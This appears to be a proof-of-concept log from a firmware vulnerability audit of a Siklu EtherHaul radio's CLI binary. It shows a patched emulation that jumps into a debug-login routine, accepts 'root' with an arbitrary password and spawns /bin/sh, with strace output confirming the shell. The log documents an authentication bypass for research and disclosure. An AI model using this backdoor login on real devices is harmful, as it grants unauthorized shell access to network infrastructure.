@@ -1,0 +1,46 @@
+# variant: force
+$ qemu-mips64 -cpu Octeon68XX -L /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Siklu/EtherHaul_1200_1200L_1200TL__B11-12/_work/rootfs -strace -E LOGNAME=admin -E HOME=/home/sw -E PATH=/home/sw/bin:/usr/bin:/bin -E SHELL=/bin/sh -E TERM=vt102 -E LD_LIBRARY_PATH=/home/sw/lib64  /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Siklu/EtherHaul_1200_1200L_1200TL__B11-12/_work/rootfs/home/sw/bin/cli.bin.emu
+# (qemu wrapped in: bwrap --bind / / --bind /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Siklu/EtherHaul_1200_1200L_1200TL__B11-12/_work/rootfs/tmp /tmp --dev /dev --proc /proc --die-with-parent)
+# cli.bin.emu = scratch copy of cli.bin with the entry trampoline at main():
+1200064e8:     	daddiu	$4, $sp, -0x800
+1200064ec:     	lui	$25, 0x120
+1200064f0:     	dsll	$25, $25, 0x8
+1200064f4:     	daddiu	$25, $25, 0x3260 <_ZN7CliLine35ProcessDualStageAuthentAndExecShellEv>
+1200064f8:     	lui	$ra, 0x120
+1200064fc:     	dsll	$ra, $ra, 0x8
+120006500:     	daddiu	$ra, $ra, 0x6ce0
+120006504:     	jr	$25
+120006508:     	nop
+# (stdin, staged) 'root\n' | 'anything\n' | 'id -u; echo SHELL_ALIVE UID=$UID LOGNAME=$LOGNAME; exit\n'
+# qemu exit code: 0
+
+# ---- pty (guest stdout + typed input) ----
+
+ Debug login: root
+
+ Password: ExecuteRootShell() Set UID rc = -1
+ExecuteRootShell() Set GID rc = -1
+id -u; echo SHELL_ALIVE UID=$UID LOGNAME=$LOGNAME; exit
+1000
+SHELL_ALIVE UID= LOGNAME=root
+
+# ---- guest syscalls (-strace, filtered) ----
+set_thread_area(0x00007e93f009a6b0) = 0
+rt_sigprocmask(SIG_UNBLOCK,[32 33],NULL,16) = 0
+write(1,0xf03c0000,1) = 1
+write(1,0xf03c0000,14) = 14
+write(1,0xf03c0000,1) = 1
+ioctl(0,TCGETS,0x00007e93f0cf2190) = 0 ({c_iflag = ICRNL|IXON,c_oflag = OPOST|ONLCR,c_cflag = B38400,CS8,CREAD,c_lflag = ISIG|ICANON|ECHO|ECHOE|ECHOK|ECHOCTL|ECHOKE|IEXTE
+ioctl(0,TCSETS,{c_iflag = ICRNL|IXON,c_oflag = OPOST|ONLCR,c_cflag = B38400,CS8,CREAD,c_lflag = ISIG|ECHOE|ECHOK|ECHOCTL|ECHOKE|IEXTEN,c_cc = "
+write(1,0xf03c0000,11) = 11
+ioctl(0,TCSETS,{c_iflag = ICRNL|IXON,c_oflag = OPOST|ONLCR,c_cflag = B38400,CS8,CREAD,c_lflag = ISIG|ICANON|ECHO|ECHOE|ECHOK|ECHOCTL|ECHOKE|IEXTEN,c_cc = "
+stat("/tmp/.rastamp",0x00007e93f0cf2190) = -1 errno=2 (No such file or directory)
+open("/tmp/.rastamp",O_WRONLY|O_CREAT|O_TRUNC,0666) = 3
+clone(CLONE_CHILD_CLEARTID|CLONE_CHILD_SETTID|0x12,child_stack=0x0000000000000000,parent_tidptr=0x0000000000000000,tls=0x0000000000000000,child_tidptr=0x00007e93f0093090)
+wait4(666518,0x7e93f0cf2270,0,(nil))666518 setuid(0,139173865399000,4832917024,139173865399000,4832917024,636012) = -1 errno=22 (Invalid argument)
+write(1,0xf03c0000,35) = 35
+setgid(0) = -1 errno=22 (Invalid argument)
+write(1,0xf03c0000,35) = 35
+execve("/bin/sh",{"sh",NULL})sh: 0: can't access tty; job control turned off
+unlink("/tmp/.rastamp") = 0
+exit_group(0)
